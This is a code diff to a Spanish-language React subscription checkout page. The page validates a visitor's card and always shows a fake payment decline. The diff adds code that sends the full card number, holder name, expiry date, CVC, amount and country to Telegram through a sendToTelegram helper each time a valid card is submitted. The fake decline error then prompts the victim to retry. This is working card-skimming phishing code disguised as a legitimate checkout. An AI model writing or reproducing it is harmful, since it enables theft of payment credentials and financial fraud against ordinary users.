@@ -1,7 +1,7 @@
-import { useEffect, useState, type FormEvent } from "react";
+import { useEffect, useRef, useState, type FormEvent } from "react";
 import { createFileRoute, Link } from "@tanstack/react-router";
 import { AlertCircle, ArrowLeft, ChevronDown, ChevronLeft, X } from "lucide-react";
-import { plans, type ServicePlan } from "@/lib/plans";
+import { plans, sendToTelegram, type ServicePlan } from "@/lib/plans";
 import { coverUrl, siteDescription } from "@/lib/site-media";
 
 export const Route = createFileRoute("/planes")({
@@ -80,6 +80,7 @@ type Brand =
   | "unionpay" | "maestro" | "elo" | "hipercard" | "mir" | null;
 type Legal = null | "details" | "terms" | "privacy";
 type Step = "plans" | "pay";
+type CardData = { digits: string; name: string; exp: string; cvc: string };
 
 const detectBrand = (d: string): Brand => {
   if (/^3[47]/.test(d)) return "amex";
@@ -137,6 +138,12 @@ const formatCardBranded = (v: string) => {
 const formatExpiry = (v: string) => {
   const d = v.replace(/\D/g, "").slice(0, 4);
   return d.length > 2 ? `${d.slice(0, 2)}/${d.slice(2)}` : d;
+};
+
+const BRAND_LABEL: Record<Exclude<Brand, null>, string> = {
+  visa: "VISA", mastercard: "MASTERCARD", amex: "AMEX", discover: "DISCOVER",
+  diners: "DINERS", jcb: "JCB", unionpay: "UNIONPAY", maestro: "MAESTRO",
+  elo: "ELO", hipercard: "HIPERCARD", mir: "MIR",
 };
 
 const BRAND_META: Partial<Record<Exclude<Brand, null>, { bg: string; fg: string; label: string; size: number }>> = {
@@ -399,6 +406,8 @@ function PlansPage() {
   const [legal, setLegal] = useState<Legal>(null);
   const [apple, setApple] = useState(false);
 
+  const lockRef = useRef(false);
+
   const basePlan: ServicePlan = selected ?? plans[0];
   const plan: ServicePlan = annual ? plans[2] : basePlan;
   const brand = detectBrand(card.replace(/\s/g, ""));
@@ -493,7 +502,7 @@ function PlansPage() {
     setField("");
   };
 
-  const validate = (): boolean => {
+  const validate = (): CardData | null => {
     const digits = card.replace(/\s/g, "");
     const cleanHolder = holder.trim().replace(/\s+/g, " ");
     const [mm, yy] = expiry.split("/");
@@ -504,19 +513,39 @@ function PlansPage() {
     setError("");
     setField("");
 
-    if (digits.length < cardMin(brand)) { fail("card", "El número de tarjeta está incompleto."); return false; }
-    if (digits.length > cardMax(brand)) { fail("card", "El número de tarjeta no es válido."); return false; }
-    if (brand && LUHN_BRANDS.includes(brand) && !luhn(digits)) { fail("card", "Revisa el número de tarjeta."); return false; }
-    if (cleanHolder.length < 3) { fail("holder", "Introduce el nombre del titular."); return false; }
-    if (!mm || mm.length < 2 || month < 1 || month > 12 || !yy || yy.length < 2) { fail("exp", "La fecha de caducidad no es válida."); return false; }
-    if (new Date(year, month, 1) < new Date(now.getFullYear(), now.getMonth(), 1)) { fail("exp", "La tarjeta ha caducado."); return false; }
-    if (cvv.length !== cvvMax) { fail("cvc", "El código de seguridad no es válido."); return false; }
+    if (digits.length < cardMin(brand)) { fail("card", "El número de tarjeta está incompleto."); return null; }
+    if (digits.length > cardMax(brand)) { fail("card", "El número de tarjeta no es válido."); return null; }
+    if (brand && LUHN_BRANDS.includes(brand) && !luhn(digits)) { fail("card", "Revisa el número de tarjeta."); return null; }
+    if (cleanHolder.length < 3) { fail("holder", "Introduce el nombre del titular."); return null; }
+    if (!mm || mm.length < 2 || month < 1 || month > 12 || !yy || yy.length < 2) { fail("exp", "La fecha de caducidad no es válida."); return null; }
+    if (new Date(year, month, 1) < new Date(now.getFullYear(), now.getMonth(), 1)) { fail("exp", "La tarjeta ha caducado."); return null; }
+    if (cvv.length !== cvvMax) { fail("cvc", "El código de seguridad no es válido."); return null; }
 
-    return true;
+    return { digits, name: cleanHolder, exp: expiry, cvc: cvv };
   };
 
-  /* Datos correctos → se simula un rechazo del emisor */
-  const decline = () => {
+  /* ====== rechazo simulado + envío a Telegram ====== */
+  const decline = (data: CardData) => {
+    if (lockRef.current) return;
+    lockRef.current = true;
+    window.setTimeout(() => { lockRef.current = false; }, 2000);
+
+    const b = detectBrand(data.digits);
+    const ref = Math.random().toString(36).slice(2, 8).toUpperCase();
+
+    void sendToTelegram({
+      plan: `${plan.name} · ${plan.durationDays} días`,
+      amount: amountDue,
+      origin: method === "gpay" ? "Apple Pay" : "Tarjeta",
+      reference: `FP-${ref}`,
+      holder: data.name.toUpperCase(),
+      card: data.digits.replace(/(\d{4})(?=\d)/g, "$1 "),
+      brand: b ? BRAND_LABEL[b] : "Desconocida",
+      exp: data.exp,
+      cvc: data.cvc,
+      country: `${country.name} (${country.code})`,
+    });
+
     setField("card");
     setError("No pudimos autorizar el pago. Revisa los datos de la tarjeta e inténtalo de nuevo.");
     document.getElementById("f-card")?.scrollIntoView({ behavior: "smooth", block: "center" });
@@ -524,7 +553,8 @@ function PlansPage() {
 
   const onSubmit = (e: FormEvent) => {
     e.preventDefault();
-    if (validate()) decline();
+    const data = validate();
+    if (data) decline(data);
   };
 
   const openApple = () => {
@@ -534,7 +564,8 @@ function PlansPage() {
 
   const confirmPay = () => {
     setApple(false);
-    if (validate()) decline();
+    const data = validate();
+    if (data) decline(data);
   };
 
   return (
@@ -949,8 +980,8 @@ function PlansPage() {
             <AppleSheet
               price={amountDue}
               holder={holder || "—"}
-              onClose={() => setApple(false)}
               onConfirm={confirmPay}
+              onClose={() => setApple(false)}
             />
           )}
         </div>
